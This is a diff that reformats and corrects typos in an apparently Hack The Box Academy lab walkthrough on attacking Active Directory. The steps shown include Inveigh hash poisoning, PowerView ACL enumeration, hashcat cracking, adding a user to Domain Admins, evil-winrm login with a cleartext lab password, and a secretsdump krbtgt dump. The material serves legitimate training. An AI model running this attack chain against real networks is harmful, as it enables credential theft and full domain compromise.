@@ -3790,16 +3979,16 @@ further details about the tool – refer to the 'LLMNR/NBT-NS Poisoning - from
 Windows' section.
 As for now, we login to the MS01 machine with 'mssqlsvc' credentials (which in
 last question we obtained it, and established that he has administrator
-privileges on the machine) (also, the steps to arrenge the RDP connection to
+privileges on the machine) (also, the steps to arrange the RDP connection to
 MS01 were detailed in previous questions). and import 'Inveigh' and
 'PowerView' tools to MS01 (the steps of how to do it were detailed in previous
 answer with other tools). Place both tools within the same directory (in this
 
 ![Figure 126.1 — Lab execution and output verification (Page 126)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p126_01.jpg)
-*_Figure 126.1 — Lab execution and output verification (Page 126)_*
+*Figure 126.1 — Lab execution and output verification (Page 126)*
 
 ![Figure 126.2 — Lab execution and output verification (Page 126)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p126_02.jpg)
-*_Figure 126.2 — Lab execution and output verification (Page 126)_*
+*Figure 126.2 — Lab execution and output verification (Page 126)*
 
 
 case it is 'C:\Users\Administrator\Inveigh-master\Inveigh-master' (I put
@@ -3807,32 +3996,35 @@ case it is 'C:\Users\Administrator\Inveigh-master\Inveigh-master' (I put
 
 Open powershell on ADMINISTRATOR, on the mentioned path.
 When powershell is open and ready, run Inveigh with the commands:
-```bash
+```powershell
 Import-Module .\Inveigh.ps1
 ```
 
-Invoke-Inveigh -NBNS Y -LLMNR Y -HTTP Y -HTTPS Y -SMB Y -
-ConsoleOutput Y -FileOutput Y
+```powershell
+Invoke-Inveigh -NBNS Y -LLMNR Y -HTTP Y -HTTPS Y -SMB Y -ConsoleOutput Y -FileOutput Y
+```
 Very quickly we will be informed that NTLMv2 hash was captured for the user
 'CT059' including the hash (that will be cracked in the next question's method):
 
 Now that we have the user – we need to determine if he has 'GenericAll' rights
 over Domain Admins group. For that we will need the 'PowerView' tool.
 We will use the commands:
-```bash
+```powershell
 Import-Module .\PowerView.ps1
-```
 $sid = Convert-NameToSid CT059
+```
 
-Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -
-eq $sid}
+```powershell
+Get-DomainObjectACL -Identity * | ? {$_.SecurityIdentifier -eq $sid}
+```
+
 Among other results we will encounter this:
 
 ![Figure 127.1 — Lab execution and output verification (Page 127)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p127_01.jpg)
-*_Figure 127.1 — Lab execution and output verification (Page 127)_*
+*Figure 127.1 — Lab execution and output verification (Page 127)*
 
 ![Figure 127.2 — Lab execution and output verification (Page 127)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p127_02.jpg)
-*_Figure 127.2 — Lab execution and output verification (Page 127)_*
+*Figure 127.2 — Lab execution and output verification (Page 127)*
 
 
 > **Lab Question (Page 128)**: Crack this user's password hash and submit the cleartext password as your answer.
@@ -3850,10 +4042,10 @@ hashcat -m 5600 hash_svc_qualys.txt rockyou.txt
 (-m is 5600 here – for NetNTLMv2):
 
 ![Figure 128.1 — Lab execution and output verification (Page 128)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p128_01.jpg)
-*_Figure 128.1 — Lab execution and output verification (Page 128)_*
+*Figure 128.1 — Lab execution and output verification (Page 128)*
 
 ![Figure 128.2 — Lab execution and output verification (Page 128)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p128_02.jpg)
-*_Figure 128.2 — Lab execution and output verification (Page 128)_*
+*Figure 128.2 — Lab execution and output verification (Page 128)*
 
 
 > **Lab Question (Page 129)**: Submit the contents of the flag.txt file on the Administrator desktop on the DC01 host.
@@ -3868,7 +4060,11 @@ genericAll rights over 'Domain Admins' group – to add the 'CT059' itself to th
 group, and get the flag from DC01.
 From a PowerShell window (In this case – it is the same PowerShell session
 from last question, on MS01 machine) – we run the command:
+
+```powershell
 runas /netonly /user:INLANEFREIGHT\CT059 powershell
+```
+
 It will create a new PowerShell terminal under the privileges of 'CT059':
 
 We will be prompted for the password, which we have.
@@ -3881,44 +4077,43 @@ Make sure first to change working directory to where-ever PowerView is
 installed (in this case it is 'C:\Users\Administrator\Inveigh-master\Inveigh-
 master'), then import the Powerview module – and then run the sequence of
 commands:
-```bash
+```powershell
 cd C:\Users\Administrator\Inveigh-master\Inveigh-master
 Import-Module .\PowerView.ps1
-```
 
-Add-DomainGroupMember -Identity "Domain Admins" -Members
-"INLANEFREIGHT\CT059"
+Add-DomainGroupMember -Identity "Domain Admins" -Members "INLANEFREIGHT\CT059"
+```
 Where the last command adds 'CT059' himself to Domain Admins group.
 
 ![Figure 129.1 — Lab execution and output verification (Page 129)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p129_01.jpg)
-*_Figure 129.1 — Lab execution and output verification (Page 129)_*
+*Figure 129.1 — Lab execution and output verification (Page 129)*
 
 ![Figure 129.2 — Lab execution and output verification (Page 129)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p129_02.jpg)
-*_Figure 129.2 — Lab execution and output verification (Page 129)_*
+*Figure 129.2 — Lab execution and output verification (Page 129)*
 
 
-When it is done – lets investigate DC01.
-First – IP , lets go to EA-PAR01-SA2 terminal and run:
+When it is done – let's investigate DC01.
+First – IP , let's go to EA-PAR01-SA2 terminal and run:
 ```bash
 nslookup SQL01.INLANEFREIGHT.LOCAL 172.16.7.3
 ```
 
 
-Next: nmap, lets see what services are running on it:
+Next: nmap, let's see what services are running on it:
 (that I did from pwnbox, as in this stage there is already 'Ligolo' routing
-enabled, howevet that can be done from EA-PAR01-SA2 machine as well)
+enabled, however that can be done from EA-PAR01-SA2 machine as well)
 ```bash
 nmap 172.16.7.3 -sV -p 1-7500
 ```
 
 ![Figure 130.1 — Lab execution and output verification (Page 130)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p130_01.jpg)
-*_Figure 130.1 — Lab execution and output verification (Page 130)_*
+*Figure 130.1 — Lab execution and output verification (Page 130)*
 
 ![Figure 130.2 — Lab execution and output verification (Page 130)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p130_02.jpg)
-*_Figure 130.2 — Lab execution and output verification (Page 130)_*
+*Figure 130.2 — Lab execution and output verification (Page 130)*
 
 ![Figure 130.3 — Lab execution and output verification (Page 130)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p130_03.jpg)
-*_Figure 130.3 — Lab execution and output verification (Page 130)_*
+*Figure 130.3 — Lab execution and output verification (Page 130)*
 
 
 There are several services that can be utilized to obtain the flag, we will take
@@ -3929,17 +4124,17 @@ evil-winrm -i 172.16.7.3 -u CT059 -p charlie1
 ```
 
 
-we enter it – and we get a powershell to DC01, with administrator privilegee.
-Lets cat the flag:
+we enter it – and we get a powershell to DC01, with administrator privilege.
+Let's cat the flag:
 ```bash
 cat C:\Users\Administrator\Desktop\flag.txt
 ```
 
 ![Figure 131.1 — Lab execution and output verification (Page 131)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p131_01.jpg)
-*_Figure 131.1 — Lab execution and output verification (Page 131)_*
+*Figure 131.1 — Lab execution and output verification (Page 131)*
 
 ![Figure 131.2 — Lab execution and output verification (Page 131)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p131_02.jpg)
-*_Figure 131.2 — Lab execution and output verification (Page 131)_*
+*Figure 131.2 — Lab execution and output verification (Page 131)*
 
 
 > **Lab Question (Page 132)**: Submit the NTLM hash for the KRBTGT account for the target domain after achieving domain compromise.
@@ -3950,14 +4145,17 @@ cat C:\Users\Administrator\Desktop\flag.txt
 #### Technical Methodology & Exploit Execution:
 
 We will run the command:
-secretsdump.py inlanefreight.local/CT059@172.16.7.3 -just-
-dc-user INLANEFREIGHT/krbtgt
+
+```bash
+secretsdump.py inlanefreight.local/CT059@172.16.7.3 -just-dc-user INLANEFREIGHT/krbtgt
+```
+
 (request krbtgt information with secretsdump tool using CT059 credentials,
 from DC01 (172.16.7.3) (where the accounts informations, including passwords
 are stored):
 
 ![Figure 132.1 — Lab execution and output verification (Page 132)](/assets/images/posts/htb-academy/active-directory-enumeration-and-attacks/p132_01.jpg)
-*_Figure 132.1 — Lab execution and output verification (Page 132)_*
+*Figure 132.1 — Lab execution and output verification (Page 132)*
 
 
 ---
